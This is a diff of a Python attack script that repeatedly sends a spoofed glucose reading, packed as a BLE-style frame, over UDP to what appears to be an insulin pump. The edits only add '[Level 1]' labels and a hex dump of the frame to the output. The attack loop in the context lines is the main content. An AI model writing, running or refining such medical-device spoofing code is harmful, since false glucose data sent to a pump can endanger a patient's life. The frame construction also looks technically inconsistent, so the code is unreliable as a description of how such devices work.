@@ -12,12 +12,13 @@ data_payload = [0xFF]
 
 ble_frame = bytearray(mac_address + gatt_uuid + data_payload)
 
-print(f"Sustained attack started on {PUMP_IP}:{PUMP_PORT}...")
+print(f"[Level 1] Sustained attack started on {PUMP_IP}:{PUMP_PORT}...")
+print(f"[Level 1] Full frame ({len(ble_frame)} bytes): {ble_frame.hex()}")
 
 try:
     while True:
         sock.sendto(ble_frame, (PUMP_IP, PUMP_PORT))
-        print(f"Sent spoofed glucose: {data_payload[0]} mg/dL")
+        print(f"[Level 1] Sent spoofed glucose: {data_payload[0]} mg/dL")
         time.sleep(5)
 except KeyboardInterrupt:
-    print("\nAttack stopped")
+    print("\n[Level 1] Attack stopped")
